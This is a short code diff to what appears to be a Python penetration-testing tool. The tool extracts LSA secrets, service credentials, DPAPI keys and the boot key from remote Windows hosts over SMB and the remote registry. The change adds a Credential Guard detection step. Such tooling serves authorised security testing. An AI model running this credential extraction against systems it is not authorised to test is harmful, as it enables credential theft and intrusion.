@@ -136,6 +136,7 @@ class LSAExtractionResult:
     dpapi_userkey: str | None = None  # hex string, e.g. "0x1a2b3c..."
     dpapi_machinekey: str | None = None  # hex string
     raw_secrets: list[str] = field(default_factory=list)  # all captured secret strings
+    credential_guard: bool | None = None  # host Credential Guard status
 
 
 def extract_lsa_secrets(
@@ -144,6 +145,7 @@ def extract_lsa_secrets(
     service_names: set[str] | None = None,
     kerberos: bool = False,
     dc_host: str | None = None,
+    detect_credential_guard: bool = False,
 ) -> LSAExtractionResult:
     """
     Extract LSA secrets via registry-only approach (no disk writes).
@@ -162,6 +164,8 @@ def extract_lsa_secrets(
         service_names: Set of service names to match _SC_* secrets against
         kerberos: Whether Kerberos auth is being used
         dc_host: DC hostname for Kerberos
+        detect_credential_guard: Also read Credential Guard registry state while
+            RemoteRegistry is already enabled (avoids a second service start/stop)
 
     Returns:
         LSAExtractionResult with service credentials and DPAPI keys
@@ -184,6 +188,17 @@ def extract_lsa_secrets(
         remote_ops = RemoteOperations(smb, kerberos, kdcHost=dc_host)
         remote_ops.enableRegistry()
         log_debug(f"{host}: RemoteRegistry enabled for LSA extraction")
+
+        if detect_credential_guard:
+            from ..smb.credguard import check_credential_guard_with_remote_ops
+
+            result.credential_guard = check_credential_guard_with_remote_ops(remote_ops)
+            if result.credential_guard is True:
+                good(f"{host}: Credential Guard detected (stored task passwords unavailable offline)")
+            elif result.credential_guard is False:
+                log_debug(f"{host}: Credential Guard not detected")
+            else:
+                log_debug(f"{host}: Credential Guard status unknown")
 
         # Extract boot key from SYSTEM registry via remote registry queries
         boot_key = remote_ops.getBootKey()
